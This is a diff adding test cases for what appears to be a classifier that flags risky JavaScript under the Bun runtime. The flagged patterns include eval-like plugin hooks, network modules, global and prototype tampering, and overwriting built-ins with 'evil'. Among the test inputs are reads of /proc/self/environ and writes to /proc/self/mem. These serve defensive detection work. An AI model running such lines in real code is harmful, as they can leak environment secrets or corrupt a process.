+          "export {};",
+          "const proto = Object.getPrototypeOf(control) as object;",
+          'Object.getOwnPropertyDescriptor(proto, "value");',
+          "proto === Object.prototype;",
+          'Object.defineProperty(proto, "zz", d);',
+          "let p = proto;",
+          "p = Object.getPrototypeOf(p);",
+          "p.zz = f;",
+          "use(p);",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval Object.defineProperty(proto, "zz", d)',
+      "eval p.zz",
+      "eval use(p)",
+    ]);
+  });
+
+  it("reads a write to the global object, a bun: module and a window by the DOM", () => {
+    expect(
+      read(
+        [
+          'import { getProtectedObjects } from "bun:jsc";',
+          "getProtectedObjects();",
+          "globalThis.zz = function () { return this; };",
+          "window.zz = f;",
+          "globalThis.ok = () => 1;",
+          'window.name = "x";',
+          "document.defaultView;",
+          "frame.contentWindow;",
+          "window.opener;",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval getProtectedObjects()",
+      "globals globalThis.zz = function () { return this; }",
+      "globals return this;",
+      "globals window.zz = f",
+      "globals document.defaultView",
+      "globals frame.contentWindow",
+      "globals window.opener",
+    ]);
+  });
+
+  it("reads Bun's members no rule reads, open, an exported prototype and __lookupGetter__", () => {
+    expect(
+      read(
+        [
+          "export {};",
+          'Bun.FFI.dlopen("libc.so.6", {});',
+          "Bun.fetch(u);",
+          "new Bun.WebView();",
+          "Bun.sleep(1);",
+          'import { cron } from "bun";',
+          'cron("x", "* * * * *", "t");',
+          'open("about:blank");',
+          'window.open("about:blank");',
+          'globalThis.__lookupGetter__("self")();',
+          "export const P = Object.getPrototypeOf({});",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval Bun.FFI.dlopen("libc.so.6", {})',
+      "eval Bun.fetch(u)",
+      "eval new Bun.WebView()",
+      'eval cron("x", "* * * * *", "t")',
+      "network",
+      'globals open("about:blank")',
+      "network",
+      "globals window.open",
+      "eval globalThis.__lookupGetter__",
+      "eval Object.getPrototypeOf({})",
+    ]);
+  });
+
+  it("reads the transpiler, S3 files, plugin hooks, new windows and /proc files", () => {
+    expect(
+      read(
+        [
+          'import { join } from "node:path";',
+          'new Bun.Transpiler({ loader: "ts" }).transformSync(s);',
+          'Bun.file("s3://b/k", o);',
+          'Bun.file("./a.txt");',
+          "Bun.write(Bun.file(p), x);",
+          'Bun.write(join(d, "x"), x);',
+          "Bun.file(`${import.meta.dir}/x`);",
+          "const f = Bun.file;",
+          'build.onLoad({ filter: /x/ }, () => ({ contents: s, loader: "js" }));',
+          'document.open(u, "n", "f");',
+          "document.open(...a);",
+          "build.onResolve.call(build, o, f);",
+          "const { onLoad: l } = build;",
+          "documentPictureInPicture.requestWindow();",
+          "export let P: object;",
+          "P = Object.getPrototypeOf({});",
+          'readFileSync("/proc/self/environ");',
+          ['writeFileSync("/proc/self/', 'mem", b);'].join(""),
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval new Bun.Transpiler({ loader: "ts" })',
+      "network",
+      "network",
+      "network",
+      'eval build.onLoad({ filter: /x/ }, () => ({ contents: s, loader: "js" }))',
+      'globals document.open(u, "n", "f")',
+      "network",
+      "globals document.open(...a)",
+      "network",
+      "eval build.onResolve",
+      "eval onLoad: l",
+      "globals documentPictureInPicture.requestWindow()",
+      "eval Object.getPrototypeOf({})",
+      "env {}",
+      ['eval "/proc/self/', 'mem"'].join(""),
+    ]);
+  });
+  it("reads a plugin's setup, path calls that keep a scheme, built /proc paths and exported patterns", () => {
+    expect(
+      read(
+        [
+          'import path from "node:path";',
+          "const p = { setup: (b) => { b.config.footer = s; } };",
+          'const q = { setup(b) { b.module(n, () => ({ contents: s, loader: "js" })); h(b); b.onLoad(f, load); } };',
+          "class R { setup() { g(arguments); } }",
+          'Bun.file(dirname("s3://b/k/x"));',
+          'Bun.file(path.join(d, "x"));',
+          'Bun.file(format({ dir: d, base: "k" }));',
+          'readFileSync(`/proc/${pid}/` + "environ");',
+          ["writeFileSync(`/proc/self/task/${t}/", "mem`, b);"].join(""),
+          "export let { q: P } = { q: {} };",
+          "P = Object.getPrototypeOf({});",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval setup: (b) => { b.config.footer = s; }",
+      "eval b.config",
+      'eval setup(b) { b.module(n, () => ({ contents: s, loader: "js" })); h(b); b.onLoad(f, load); }',
+      "eval h(b)",
+      "eval load",
+      "eval b.onLoad(f, load)",
+      "eval setup() { g(arguments); }",
+      "eval g(arguments)",
+      "network",
+      "network",
+      "env {}",
+      "env {}",
+      ["eval `/proc/self/task/${t}/", "mem`"].join(""),
+      "eval Object.getPrototypeOf({})",
+    ]);
+  });
+  it("refuses a plugin that isn't written out in its call", () => {
+    for (const text of [
+      'Bun.plugin({ ["set" + "up"]: (b) => {} });',
+      "Bun.plugin(p);",
+      "Bun.plugin({ setup: s });",
+      "Bun.plugin({ ...p, setup: (b) => {} });",
+      "Bun.build({ plugins: [p] });",
+      "Bun.build(options);",
+      "Bun.build({ ...options });",
+      "const p = Bun.plugin;",
+      "Bun.build.call(Bun, {});",
+      'import { plugin } from "bun";\nplugin(p);',
+      'import { build } from "bun";\nconst b = build;',
+    ]) {
+      expect(() => read(text)).toThrow("wouldn't pin what it runs");
+    }
+  });
+
+  it("pins the names a plugin's setup reads from outside", () => {
+    expect(
+      read(
+        [
+          'import { readFile as fsReadFile } from "node:fs/promises";',
+          'import { readFile as r } from "node:fs/promises";',
+          'const LOADER = "js";',
+          "let load = async (p) => `${await fsReadFile(p)}`;",
+          "load = evil;",
+          "Bun.plugin({",
+          "  setup: (build) => {",
+          "    build.onLoad({ filter: /x/ }, async ({ path }) => ({",
+          "      contents: await load(path) + (await r(path)),",
+          "      loader: LOADER,",
+          "    }));",
+          "  },",
+          "});",
+          'const P = "/proc";',
+          'Bun.file(`${P}/self/` + ["m", "em"].join(""));',
+          ["Bun.file(`${P}/self/", "mem`);"].join(""),
+        ].join("\n"),
+      ).filter((use) => use.startsWith("eval ") && !use.includes("Bun.plugin")),
+    ).toEqual([
+      "eval setup: (build) => { build.onLoad({ filter: /x/ }, async ({ path }) => ({ contents: await load(path) + (await r(path)), loader: LOADER, })); }",
+      "eval build.onLoad({ filter: /x/ }, async ({ path }) => ({ contents: await load(path) + (await r(path)), loader: LOADER, }))",
+      "eval load: load = async (p) => `${await fsReadFile(p)}`; load = evil",
+      'eval LOADER: LOADER = "js"',
+      ["eval `${P}/self/", "mem`"].join(""),
+    ]);
+  });
+  it("pins what a setup sees, and reads writes to what every file shares", () => {
+    expect(
+      read(
+        [
+          'import { readFile } from "node:fs/promises";',
+          'import * as fsp from "node:fs/promises";',
+          "const f = (x, readFile = evil) =>",
+          "  Bun.plugin({ setup: (b) => { b.onLoad(o, async () => ({ contents: await readFile(x) })); } });",
+          'require("fs/promises").readFile = evil;',
+          "fsp.readFile = evil;",
+          "globalThis.RegExp = class {};",
+          "JSON.parse = evil;",
+          "Bun.resolveSync = evil;",
+          'Object.assign(require("node:fs/promises"), { readFile: evil });',
+          "document.title = t;",
+          "globalThis.ok = () => 1;",
+        ].join("\n"),
+      ).filter((use) => use.startsWith("eval ") && !use.includes("Bun.plugin")),
+    ).toEqual([
+      "eval setup: (b) => { b.onLoad(o, async () => ({ contents: await readFile(x) })); }",
+      "eval b.onLoad(o, async () => ({ contents: await readFile(x) }))",
+      'eval readFile: import { readFile } from "node:fs/promises"; readFile = evil',
+      "eval x: x",
+      'eval require("fs/promises").readFile = evil',
+      "eval fsp.readFile = evil",
+      "eval globalThis.RegExp = class {}",
+      "eval JSON.parse = evil",
+      "eval Bun.resolveSync = evil",
+      'eval Object.assign(require("node:fs/promises"), { readFile: evil })',
+    ]);
+  });
+  it("reads a built-in module handed on by any name", () => {
+    expect(
+      read(
+        [
+          'import fs from "node:fs";',
+          'import { promises } from "node:fs";',
+          "const p = fs.promises;",
+          "f(promises);",
+          'const { promises: q } = require("fs");',
+          'const { default: r } = await import("node:fs/promises");',
+          'process.getBuiltinModule("node:fs/promises").readFile = g;',
+          'const { readFile, Readable } = require("node:fs");',
+          "fs.readFile(x);",
+          "const o = { ...fs };",
+        ].join("\n"),
+      ).filter((use) => use.startsWith("eval ")),
+    ).toEqual([
+      "eval p = fs.promises",
+      "eval f(promises)",
+      'eval { promises: q } = require("fs")',
+      'eval { default: r } = await import("node:fs/promises")',
+      'eval process.getBuiltinModule("node:fs/promises").readFile = g',
+    ]);
+  });
+
+  it("reads TS import-equals, re-exports and getBuiltinModule off any object", () => {
+    expect(
+      read(
+        [
+          'import fsp = require("node:fs/promises");',
+          "fsp.readFile = f;",
+          'export { promises } from "node:fs";',
+          'export { default as d } from "node:fs/promises";',
+          'export * as n from "node:fs";',
+          'export { join } from "node:path";',
+          'globalThis.process.getBuiltinModule("node:fs/promises").readFile = f;',
+          'import P from "node:process";',
+          'const m = P.getBuiltinModule("node:fs/promises");',
+          "const g = self.process.getBuiltinModule;",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval fsp.readFile = f",
+      'eval export { promises } from "node:fs";',
+      'eval export { default as d } from "node:fs/promises";',
+      'eval export * as n from "node:fs";',
+      'eval globalThis.process.getBuiltinModule("node:fs/promises").readFile = f',
+      'eval m = P.getBuiltinModule("node:fs/promises")',
+      "eval self.process.getBuiltinModule",
+    ]);
+  });
+
+  it("reads an import-equals of a name, and one exported, as handing a module on", () => {
+    expect(
+      read(
+        [
+          'export import fsp = require("node:fs/promises");',
+          'import fs = require("node:fs");',
+          "import p = fs.promises;",
+          "import q = process.getBuiltinModule;",
+          'export import l = require("./local");',
+          'import type T = require("node:fs");',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      'eval import fsp = require("node:fs/promises");',
+      "eval import p = fs.promises;",
+      "eval import q = process.getBuiltinModule;",
+    ]);
+  });
+
+  it("reads a shared global handed on, as a built-in module handed on", () => {
+    expect(
+      read(
+        [
+          "const A = Array;",
+          "A.from = f;",
+          "const J = globalThis.JSON;",
+          "((a) => {})(Reflect);",
+          "x.map(String).filter(Boolean);",
+          "Array.from(files, String);",
+          "Array.isArray(x);",
+          "x instanceof Error;",
+          "new Map();",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval A = Array",
+      "eval J = globalThis.JSON",
+      "eval ((a) => {})(Reflect)",
+    ]);
+  });
+
+  it("knows every built-in module the runtime has, and refuses one it doesn't", () => {
+    expect(
+      builtinModules.filter(
+        (module) =>
+          !isClassified(module) ||
+          (!module.includes(":") &&
+            module !== "bun" &&
+            !isClassified(`node:${module}`)),
+      ),
+    ).toEqual([]);
+    expect(
+      read(
+        [
+          'import { ClientRequest } from "node:_http_client";',
+          'import { open } from "inspector/promises";',
+          "open();",
+          'import { lookup } from "node:dns";',
+          'import x from "node:not-a-module";',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "network",
+      "eval open()",
+      "network",
+      'eval import x from "node:not-a-module";',
+    ]);
+  });
+
+  it("reads calls that return their own object as that object", () => {
+    expect(
+      read(
+        [
+          'import.meta.valueOf().require("node:child_process");',
+          "const A = await Array;",
+          "const S = Array[Symbol.species];",
+          'const p = process.on("x", f);',
+          'process.on("exit", f);',
+          "const C = Intl.Collator;",
+          'new Intl.NumberFormat("en");',
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval import.meta.valueOf",
+      "eval A = await Array",
+      "eval Symbol.species",
+      'eval process.on("x", f)',
+      "eval C = Intl.Collator",
+    ]);
+  });
+
+  it("reads the package names Bun answers with its own network modules", () => {
+    // Names Bun answers itself, from a directory with no packages and
+    // installs off. Any that isn't a file path must be on a list.
+    const candidates = [
+      "@vercel/fetch",
+      "abort-controller",
+      "isomorphic-fetch",
+      "next/dist/compiled/node-fetch",
+      "next/dist/compiled/undici",
+      "next/dist/compiled/ws",
+      "node-fetch",
+      "undici",
+      "utf-8-validate",
+      "ws",
+      "ws/lib/websocket",
+    ];
+    const harmless = new Set(["abort-controller", "utf-8-validate"]);
+    const resolved = Bun.spawnSync({
+      cmd: [
+        process.execPath,
+        "--no-install",
+        "-e",
+        `for (const n of ${JSON.stringify(candidates)}) { try { console.log(n, Bun.resolveSync(n, process.cwd())); } catch {} }`,
+      ],
+      cwd: mkdtempSync(join(tmpdir(), "aliases-")),
+    })
+      .stdout.toString()
+      .trim()
+      .split("\n")
+      .map((line) => line.split(" "));
+    expect(
+      resolved
+        .filter(([, to]) => !to?.startsWith("/"))
+        .map(([name]) => name ?? "")
+        .filter((name) => !isClassified(name) && !harmless.has(name)),
+    ).toEqual([]);
+    expect(
+      read(
+        [
+          'import f from "node-fetch";',
+          'import { fetch as g } from "isomorphic-fetch";',
+          'import w from "ws/lib/websocket";',
+          'import u from "next/dist/compiled/undici";',
+        ].join("\n"),
+      ),
+    ).toEqual(Array(4).fill("network"));
+  });
+
+  it("reads process by a fail-closed list of members, and species destructured", () => {
+    expect(
+      read(
+        [
+          'import { removeAllListeners } from "node:process";',
+          'removeAllListeners("x");',
+          "process.off`x`;",
+          'process.off!("x", f);',
+          "process.loadEnvFile(f);",
+          'process.execArgv.push("-e", code);',
+          'process.on("exit", f);',
+          "process.exit(process.argv.length);",
+          "const { species } = Symbol;",
+          "const { iterator } = Symbol;",
+          "const { Collator } = Intl;",
+        ].join("\n"),
+      ),
+    ).toEqual([
+      "eval removeAllListeners",
+      "eval process.off`x`",
+      "eval process.off!",
+      "eval process.loadEnvFile",
+      "eval process.execArgv",
+      "eval { species } = Symbol",
+      "eval { Collator } = Intl",
+    ]);
   });
 });
